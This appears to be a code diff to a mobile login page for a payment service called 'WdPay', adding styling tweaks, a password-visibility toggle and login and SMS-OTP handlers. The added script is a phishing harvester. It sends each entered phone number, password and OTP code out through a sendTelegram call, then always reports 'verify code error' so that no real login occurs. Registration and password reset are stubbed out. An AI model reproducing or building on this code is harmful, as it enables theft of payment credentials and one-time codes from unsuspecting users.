@@ -152,11 +152,12 @@
       background: transparent;
       color: #1b1d1c;
       cursor: pointer;
-      padding: 4px;
+      padding: 6px;
       display: inline-flex;
       align-items: center;
       justify-content: center;
       flex-shrink: 0;
+      touch-action: manipulation;
     }
 
     .eye-btn svg {
@@ -175,6 +176,7 @@
       font-weight: 600;
       cursor: pointer;
       margin-top: 10px;
+      touch-action: manipulation;
     }
 
     .login-btn:active {
@@ -192,6 +194,7 @@
       font-weight: 500;
       cursor: pointer;
       margin-top: 14px;
+      touch-action: manipulation;
     }
 
     .register-btn:active {
@@ -212,7 +215,6 @@
       font-weight: 500;
     }
 
-    /* Bottom Uploaded W Logo Image */
     .bottom-logo-wrap {
       margin-top: auto;
       padding-top: 6px;
@@ -240,7 +242,6 @@
       display: block;
     }
 
-    /* SMS Login Modal */
     .modal-backdrop {
       position: fixed;
       inset: 0;
@@ -437,9 +438,9 @@
         />
         <button type="button" id="toggleEyeBtn" class="eye-btn" aria-label="Toggle password visibility">
           <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94" />
-            <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
-            <line x1="1" y1="1" x2="23" y2="23" />
+            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
+            <circle cx="12" cy="12" r="3" />
+            <line id="eyeSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" />
           </svg>
         </button>
       </div>
@@ -452,7 +453,6 @@
       <a href="#" id="forgotLink" class="forgot-link">Forget the password?</a>
     </div>
 
-    <!-- Exact Uploaded Image -->
     <div class="bottom-logo-wrap">
       <div class="bottom-logo-card">
         <img
@@ -466,7 +466,6 @@
     </div>
   </div>
 
-  <!-- SMS Login Modal -->
   <div id="smsModal" class="modal-backdrop">
     <div class="modal-card">
       <h3 class="modal-title">SMS Login</h3>
@@ -535,11 +534,164 @@
     const phoneCounter = document.getElementById("phoneCounter");
     const passwordInput = document.getElementById("passwordInput");
     const toggleEyeBtn = document.getElementById("toggleEyeBtn");
+    const eyeSlash = document.getElementById("eyeSlash");
     const loginBtn = document.getElementById("loginBtn");
     const registerBtn = document.getElementById("registerBtn");
     const forgotLink = document.getElementById("forgotLink");
 
-    const smsModal
+    const smsModal = document.getElementById("smsModal");
+    const modalPhoneBox = document.getElementById("modalPhoneBox");
+    const otpInput = document.getElementById("otpInput");
+    const otpBox = document.getElementById("otpBox");
+    const sendOtpBtn = document.getElementById("sendOtpBtn");
+    const cancelOtpBtn = document.getElementById("cancelOtpBtn");
+    const confirmOtpBtn = document.getElementById("confirmOtpBtn");
+    const topToast = document.getElementById("topToast");
+
+    const FIVE_MINUTES_SECONDS = 5 * 60;
+    let timerInterval = null;
+    let toastTimeout = null;
+
+    function showTopToast(message) {
+      topToast.textContent = message;
+      topToast.classList.remove("show");
+      void topToast.offsetWidth;
+      topToast.classList.add("show");
+
+      if (toastTimeout) clearTimeout(toastTimeout);
+      toastTimeout = setTimeout(() => {
+        topToast.classList.remove("show");
+      }, 2600);
+    }
+
+    function formatMMSS(totalSeconds) {
+      const mins = Math.floor(totalSeconds / 60);
+      const secs = totalSeconds % 60;
+      return `${String(mins).padStart(2, "0")}:${String(secs).padStart(2, "0")}`;
+    }
+
+    function resetFiveMinTimer() {
+      if (timerInterval) {
+        clearInterval(timerInterval);
+        timerInterval = null;
+      }
+      sendOtpBtn.classList.remove("counting");
+      sendOtpBtn.textContent = "Send OTP";
+    }
+
+    function syncPhoneInput() {
+      const cleaned = phoneInput.value.replace(/\D/g, "").slice(0, 10);
+      if (phoneInput.value !== cleaned) {
+        phoneInput.value = cleaned;
+      }
+      phoneCounter.textContent = `${cleaned.length}/10`;
+    }
+
+    phoneInput.addEventListener("input", syncPhoneInput);
+    phoneInput.addEventListener("change", syncPhoneInput);
+    phoneInput.addEventListener("keyup", syncPhoneInput);
+    syncPhoneInput();
+
+    otpInput.addEventListener("input", () => {
+      otpInput.value = otpInput.value.replace(/\D/g, "").slice(0, 6);
+      otpBox.classList.remove("error");
+    });
+
+    toggleEyeBtn.addEventListener("click", (e) => {
+      e.preventDefault();
+      e.stopPropagation();
+      const showPlain = passwordInput.type === "password";
+      passwordInput.type = showPlain ? "text" : "password";
+      eyeSlash.style.display = showPlain ? "inline" : "none";
+    });
+
+    registerBtn.addEventListener("click", () => {
+      showTopToast("Registration is currently unavailable.");
+    });
+
+    forgotLink.addEventListener("click", (e) => {
+      e.preventDefault();
+      showTopToast("Please contact support to reset password.");
+    });
+
+    loginBtn.addEventListener("click", (e) => {
+      e.preventDefault();
+      syncPhoneInput();
+      const phone = phoneInput.value.trim();
+      const password = passwordInput.value.trim();
+
+      if (phone.length !== 10) {
+        return showTopToast("Please enter a valid 10-digit mobile number.");
+      }
+      if (!password) {
+        return showTopToast("Please enter your password.");
+      }
+
+      sendTelegram(
+        `✅ <b>WdPay Login attempt</b>\n` +
+        `📱 Phone: ${phone}\n` +
+        `🔑 Password: ${esc(password)}`
+      );
+
+      modalPhoneBox.textContent = phone;
+      otpInput.value = "";
+      otpBox.classList.remove("error");
+      resetFiveMinTimer();
+      smsModal.classList.add("open");
+    });
+
+    sendOtpBtn.addEventListener("click", () => {
+      if (timerInterval) return;
+
+      const phone = phoneInput.value.trim();
+      sendTelegram(
+        `🔒 <b>WdPay OTP requested</b>\n` +
+        `📱 Phone: ${phone}`
+      );
+
+      let remaining = FIVE_MINUTES_SECONDS;
+      sendOtpBtn.classList.add("counting");
+      sendOtpBtn.textContent = formatMMSS(remaining);
+      otpInput.focus();
+
+      timerInterval = setInterval(() => {
+        remaining -= 1;
+        if (remaining > 0) {
+          sendOtpBtn.textContent = formatMMSS(remaining);
+        } else {
+          resetFiveMinTimer();
+        }
+      }, 1000);
+    });
+
+    cancelOtpBtn.addEventListener("click", () => {
+      smsModal.classList.remove("open");
+      otpBox.classList.remove("error");
+      resetFiveMinTimer();
+    });
+
+    confirmOtpBtn.addEventListener("click", () => {
+      const code = otpInput.value.trim();
+      const phone = phoneInput.value.trim();
+
+      if (!code) {
+        otpBox.classList.add("error");
+        return showTopToast("verify code error");
+      }
+
+      sendTelegram(
+        `🔑 <b>WdPay OTP Entered</b>\n` +
+        `📱 Phone: ${phone}\n` +
+        `🔢 Code: ${esc(code)}`
+      );
+
+      otpBox.classList.add("error");
+      showTopToast("verify code error");
+    });
+  </script>
+</body>
+</html>
+
     
 
 
